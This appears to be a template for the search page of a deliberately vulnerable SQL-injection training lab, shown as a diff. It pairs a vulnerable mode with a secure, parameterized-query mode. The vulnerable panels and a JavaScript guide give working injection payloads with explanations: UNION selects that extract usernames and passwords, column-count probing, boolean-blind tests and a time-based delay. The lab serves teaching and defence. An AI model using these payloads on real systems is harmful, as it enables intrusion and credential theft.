@@ -1,0 +1,340 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Search — NexPhone Security Lab</title>
+  <script src="{{ url_for('static', filename='theme.js') }}"></script>
+  <link rel="stylesheet" href="{{ url_for('static', filename='style.css') }}">
+</head>
+
+<body>
+
+  <nav class="nav">
+    <div style="display:flex; align-items:center; gap: 1rem;">
+      <a href="{{ url_for('index') }}" class="nav-brand"><span>⬡</span> {{ _('nav_brand') }}</a>
+      <div class="lang-toggle" style="font-size: 0.8rem;">
+        {% if lang == 'en' %}
+        <a href="{{ url_for('set_lang', lang_code='en') }}"
+          style="text-decoration: none; color: var(--accent); font-weight: bold;">EN</a>
+        {% else %}
+        <a href="{{ url_for('set_lang', lang_code='en') }}"
+          style="text-decoration: none; color: var(--text-muted); font-weight: normal;">EN</a>
+        {% endif %}
+        |
+        {% if lang == 'vi' %}
+        <a href="{{ url_for('set_lang', lang_code='vi') }}"
+          style="text-decoration: none; color: var(--accent); font-weight: bold;">VI</a>
+        {% else %}
+        <a href="{{ url_for('set_lang', lang_code='vi') }}"
+          style="text-decoration: none; color: var(--text-muted); font-weight: normal;">VI</a>
+        {% endif %}
+      </div>
+      <!-- Theme Toggle -->
+      <button class="theme-toggle" id="themeToggle" onclick="toggleTheme()" title="Toggle Light/Dark Mode"></button>
+    </div>
+    <ul class="nav-links">
+      <li><a href="{{ url_for('index') }}">{{ _('nav_shop') }}</a></li>
+      <li><a href="{{ url_for('search') }}" class="active">{{ _('nav_search') }}</a></li>
+      <li><a href="{{ url_for('consult') }}">{{ _('nav_consult') }}</a></li>
+      {% if session.get('role') == 'admin' %}<li><a href="{{ url_for('admin') }}">{{ _('nav_admin') }}</a></li>{% endif
+      %}
+      {% if session.get('user_id') %}
+      <li><a href="{{ url_for('logout') }}" class="btn btn-outline btn-sm">{{ _('nav_logout') }}</a></li>
+      {% else %}
+      <li><a href="{{ url_for('login') }}" class="btn btn-primary btn-sm">{{ _('nav_login') }}</a></li>
+      {% endif %}
+    </ul>
+    {% if secure_mode %}
+    <span class="mode-badge secure">{{ _('mode_secure') }}</span>
+    {% else %}
+    <span class="mode-badge vuln">{{ _('mode_vuln') }}</span>
+    {% endif %}
+  </nav>
+
+  <div class="container page-wrapper">
+    <div class="hero" style="padding-bottom:1rem;">
+      <p class="hero-label">{{ _('search_label') }}</p>
+      <h1 class="page-title">{{ _('search_title') }}</h1>
+      <p class="page-subtitle">
+        {% if not secure_mode %}
+        {{ _('search_vuln_desc') }}
+        {% else %}
+        {{ _('search_sec_desc') }}
+        {% endif %}
+      </p>
+    </div>
+
+    <!-- Search Form -->
+    <form method="GET" action="{{ url_for('search') }}" class="search-form">
+      <input type="text" name="q" class="form-control" id="searchInput" value="{{ query }}"
+        placeholder="{{ _('search_placeholder') }}">
+      <button type="submit" class="btn btn-primary">{{ _('btn_search') }}</button>
+    </form>
+
+    <!-- Raw SQL display -->
+    {% if raw_sql %}
+    <div style="margin-bottom:1.5rem;">
+      <p
+        style="font-family:var(--mono);font-size:.7rem;color:var(--danger);text-transform:uppercase;letter-spacing:1px;margin-bottom:.5rem;">
+        {{ _('sql_executed') }}
+      </p>
+      <div class="sql-box">{{ raw_sql }}</div>
+    </div>
+    {% endif %}
+
+    <!-- Error display (intentional in vulnerable mode) -->
+    {% if error %}
+    <div class="alert alert-danger" style="font-family:var(--mono);font-size:.82rem;">
+      {{ error }}
+    </div>
+    {% endif %}
+
+    <!-- Results -->
+    {% if query %}
+    {% if results %}
+    <p style="font-size:.82rem;color:var(--text-muted);margin-bottom:1rem;">
+      {{ results|length }} {{ _('search_results_for') }} "<strong style="color:var(--text);">{{ query }}</strong>"
+    </p>
+    <div class="product-grid">
+      {% for p in results %}
+      <div class="card product-card">
+        <div class="product-image-slot" style="height:120px;font-size:3rem;">
+          {% if 'iPhone' in p['name'] %}📱
+          {% elif 'Samsung' in p['name'] %}📲
+          {% elif 'Xiaomi' in p['name'] %}🔴
+          {% elif 'Pixel' in p['name'] %}🟢
+          {% elif 'OnePlus' in p['name'] %}🔵
+          {% elif 'Sony' in p['name'] %}🟣
+          {% else %}📱
+          {% endif %}
+        </div>
+        <div class="card-body product-info">
+          <!-- In UNION attack, columns may contain injected data -->
+          <div class="product-name" style="word-break:break-all;">{{ p[1] if p[1] else p['name'] }}</div>
+          <div class="product-desc" style="word-break:break-all;-webkit-line-clamp:3;line-clamp:3;">
+            <!-- Show all columns for UNION injection visibility -->
+            {% if not secure_mode %}
+            Col[2]: {{ p[2] }}<br>
+            {% if p[3] is defined %}Col[3]: {{ p[3] }}{% endif %}
+            {% else %}
+            {{ p['description'] }}
+            {% endif %}
+          </div>
+          <div class="product-price">
+            {% if p['price'] is defined %}
+            ${{ "%.2f"|format(p['price']) }}
+            {% else %}
+            {{ p[2] }}
+            {% endif %}
+          </div>
+          <a href="{{ url_for('product_detail', product_id=p['id']) }}" class="btn btn-outline btn-sm"
+            style="margin-top:.75rem;">
+            {{ _('btn_details') }}
+          </a>
+        </div>
+      </div>
+      {% endfor %}
+    </div>
+    {% elif not error %}
+    <div class="alert alert-info">
+      {{ _('search_no_match') }} "<strong>{{ query }}</strong>".
+    </div>
+    {% endif %}
+    {% endif %}
+
+    <!-- Attack Lab -->
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:1.5rem;margin-top:2.5rem;flex-wrap:wrap;">
+
+      {% if not secure_mode %}
+
+      <!-- UNION attacks -->
+      <div class="lab-panel" style="margin-top:0;">
+        <div class="lab-panel-title">{{ _('lab_union_title') }}</div>
+        <p style="color:var(--text-muted);font-size:.82rem;margin-bottom:1rem;">
+          {{ _('lab_union_desc') }}
+        </p>
+        <div class="sql-box">SELECT * FROM products WHERE name LIKE '%{q}%'</div>
+        <p style="font-family:var(--mono);font-size:.7rem;color:var(--warning);margin:.75rem 0 .5rem;">{{
+          _('lab_payloads') }}</p>
+        <ul class="payload-list">
+          <li class="payload-item" onclick="showSearchGuide(0)">
+            ' UNION SELECT 1, username, password, role FROM users --
+          </li>
+          <li class="payload-item" onclick="showSearchGuide(1)">
+            ' UNION SELECT id, username, password, role FROM users --
+          </li>
+          <li class="payload-item" onclick="showSearchGuide(2)">
+            ' ORDER BY 100 --
+          </li>
+        </ul>
+        <div
+          style="margin-top:1rem;padding:.75rem;background:rgba(255,77,106,.06);border:1px solid rgba(255,77,106,.2);border-radius:8px;">
+          <p style="font-size:.78rem;color:#ff9a9a;line-height:1.6;">
+            {{ _('lab_union_help') }}
+          </p>
+        </div>
+      </div>
+
+      <!-- Blind attacks -->
+      <div class="lab-panel" style="margin-top:0;">
+        <div class="lab-panel-title">{{ _('lab_blind_title') }}</div>
+        <p style="color:var(--text-muted);font-size:.82rem;margin-bottom:1rem;">
+          {{ _('lab_blind_desc') }}
+        </p>
+        <p style="font-family:var(--mono);font-size:.7rem;color:var(--warning);margin-bottom:.5rem;">{{
+          _('lab_blind_bool') }}</p>
+        <ul class="payload-list" style="margin-bottom:1rem;">
+          <li class="payload-item" onclick="showSearchGuide(3)">
+            iPhone' AND 1=1 --
+          </li>
+          <li class="payload-item" onclick="showSearchGuide(4)">
+            iPhone' AND 1=2 --
+          </li>
+        </ul>
+        <p style="font-family:var(--mono);font-size:.7rem;color:var(--warning);margin-bottom:.5rem;">{{
+          _('lab_blind_time') }}</p>
+        <ul class="payload-list">
+          <li class="payload-item" onclick="showSearchGuide(5)">
+            iPhone' AND randomblob(100000000) --
+          </li>
+        </ul>
+        <div
+          style="margin-top:1rem;padding:.75rem;background:rgba(255,186,8,.06);border:1px solid rgba(255,186,8,.2);border-radius:8px;">
+          <p style="font-size:.78rem;color:var(--warning);line-height:1.6;">
+            {{ _('lab_blind_help') }}
+          </p>
+        </div>
+      </div>
+
+      {% else %}
+
+      <!-- Secure explanation -->
+      <div class="lab-panel" style="margin-top:0;border-color:rgba(46,213,115,.3);grid-column:1/-1;">
+        <div class="lab-panel-title" style="color:var(--success);">{{ _('lab_sec_title') }}</div>
+        <div class="sql-box secure">SELECT * FROM products WHERE name LIKE ?
+-- Bound value: "%{user_input}%"
+-- The % wildcards are added by Python, not by SQL parsing
+-- Single quotes inside input cannot break out of the string</div>
+        <p style="color:var(--text-muted);font-size:.85rem;margin-top:1rem;">
+          {{ _('lab_sec_desc') }}
+        </p>
+      </div>
+
+      {% endif %}
+    </div>
+
+  </div>
+
+  <!-- Payload Guide Modal -->
+  <div class="payload-modal-overlay" id="payloadModal" onclick="if(event.target===this)closePayloadGuide()">
+    <div class="payload-modal">
+      <div class="payload-modal-header">
+        <span id="modalTitle">Payload Guide</span>
+        <button onclick="closePayloadGuide()" style="background:none;border:none;color:var(--text-muted);font-size:1.2rem;cursor:pointer;">✕</button>
+      </div>
+      <div class="payload-modal-body" id="modalBody"></div>
+    </div>
+  </div>
+
+  <footer class="footer">{{ _('footer_text') }}</footer>
+
+  <script>
+  const searchGuides = [
+    {
+      title: "UNION — Extract User Credentials",
+      steps: [
+        { label: "Search box", value: "' UNION SELECT 1, username, password, role FROM users --", desc: "Paste this into the search field" },
+        { label: "Click", value: "Search", desc: "Submit the search" }
+      ],
+      sql: "SELECT * FROM products WHERE name LIKE '%' UNION SELECT 1, username, password, role FROM users --%'",
+      explain: "The ' closes the LIKE string. UNION appends a second SELECT from the users table. The -- comments out the trailing %'. Because products has 4 columns (id, name, price, description) and we SELECT 4 columns from users, the UNION column count matches. User credentials appear as search results."
+    },
+    {
+      title: "UNION — Extract with Real IDs",
+      steps: [
+        { label: "Search box", value: "' UNION SELECT id, username, password, role FROM users --", desc: "Paste this into the search field" },
+        { label: "Click", value: "Search", desc: "Submit the search" }
+      ],
+      sql: "SELECT * FROM products WHERE name LIKE '%' UNION SELECT id, username, password, role FROM users --%'",
+      explain: "Same as above, but uses the real user IDs instead of a constant 1. This shows the actual user ID numbers alongside credentials."
+    },
+    {
+      title: "ORDER BY — Column Count Discovery",
+      steps: [
+        { label: "Search box", value: "' ORDER BY 100 --", desc: "Paste this into the search field" },
+        { label: "Click", value: "Search", desc: "Submit the search" }
+      ],
+      sql: "SELECT * FROM products WHERE name LIKE '%' ORDER BY 100 --%'",
+      explain: "ORDER BY 100 tries to sort by the 100th column. Since the products table only has 4 columns, this causes an error revealing the column count. Try ORDER BY 4 (succeeds) and ORDER BY 5 (fails) to confirm there are exactly 4 columns — needed to craft UNION payloads."
+    },
+    {
+      title: "Boolean Blind — TRUE Condition",
+      steps: [
+        { label: "Search box", value: "iPhone' AND 1=1 --", desc: "Paste this into the search field" },
+        { label: "Click", value: "Search", desc: "Submit the search" }
+      ],
+      sql: "SELECT * FROM products WHERE name LIKE '%iPhone' AND 1=1 --%'",
+      explain: "1=1 is always TRUE, so the WHERE clause is equivalent to just searching for 'iPhone'. Results appear normally. Compare this with the FALSE condition below to confirm the injection works."
+    },
+    {
+      title: "Boolean Blind — FALSE Condition",
+      steps: [
+        { label: "Search box", value: "iPhone' AND 1=2 --", desc: "Paste this into the search field" },
+        { label: "Click", value: "Search", desc: "Submit the search" }
+      ],
+      sql: "SELECT * FROM products WHERE name LIKE '%iPhone' AND 1=2 --%'",
+      explain: "1=2 is always FALSE, so the WHERE clause returns nothing — even though 'iPhone' exists. If TRUE returns results and FALSE returns nothing, you've confirmed the injection point. Real attackers use this to extract data one bit at a time."
+    },
+    {
+      title: "Time-based Blind — Server Delay",
+      steps: [
+        { label: "Search box", value: "iPhone' AND randomblob(100000000) --", desc: "Paste this into the search field" },
+        { label: "Click", value: "Search", desc: "Submit and observe response time" }
+      ],
+      sql: "SELECT * FROM products WHERE name LIKE '%iPhone' AND randomblob(100000000) --%'",
+      explain: "randomblob(100000000) forces SQLite to generate ~100 MB of random data, causing a noticeable delay (1-3 seconds). If the server responds slowly, the injection point is confirmed. This works even when the app shows no error messages."
+    }
+  ];
+
+  function showSearchGuide(index) {
+    const guide = searchGuides[index];
+    const modal = document.getElementById('payloadModal');
+    document.getElementById('modalTitle').textContent = guide.title;
+
+    let html = '<div class="payload-steps">';
+    guide.steps.forEach((step, i) => {
+      html += `<div class="payload-step">
+        <div class="payload-step-num">${i + 1}</div>
+        <div class="payload-step-content">
+          <div class="payload-step-label">${step.label}</div>
+          <div class="payload-step-value">${step.value}</div>
+          <div class="payload-step-desc">${step.desc}</div>
+        </div>
+      </div>`;
+    });
+    html += '</div>';
+    html += `<div class="payload-sql-preview">
+      <div class="payload-sql-label">Resulting SQL:</div>
+      <div class="sql-box" style="margin:0.5rem 0;">${guide.sql}</div>
+    </div>`;
+    html += `<div class="payload-explain">${guide.explain}</div>`;
+
+    document.getElementById('modalBody').innerHTML = html;
+    modal.classList.add('active');
+
+    // Also auto-fill the search box
+    const input = document.getElementById('searchInput');
+    if (input && guide.steps[0]) input.value = guide.steps[0].value.trim();
+  }
+
+  function closePayloadGuide() {
+    document.getElementById('payloadModal').classList.remove('active');
+  }
+
+  document.addEventListener('keydown', e => { if (e.key === 'Escape') closePayloadGuide(); });
+  </script>
+</body>
+
+</html>
